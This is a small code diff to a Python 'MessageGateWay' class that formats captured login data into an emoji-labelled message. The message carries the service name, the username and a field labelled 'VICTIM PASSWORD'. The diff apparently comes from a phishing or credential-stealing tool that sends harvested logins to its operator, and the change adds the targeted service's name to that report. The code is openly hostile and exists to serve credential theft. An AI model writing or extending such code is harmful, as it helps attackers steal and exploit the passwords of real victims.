@@ -9,6 +9,7 @@ class MessageGateWay:
         match self.data.get("type"):
             case "credentials":
                 return (
+                    f"🌐 *SERVICE:* `{self.data.get('service')}`\n\n"
                     f"👤 *USERNAME:* `{self.data.get('username')}`\n\n"
                     f"🔑 *VICTIM PASSWORD:* `{self.data.get('password')}`"
                 )
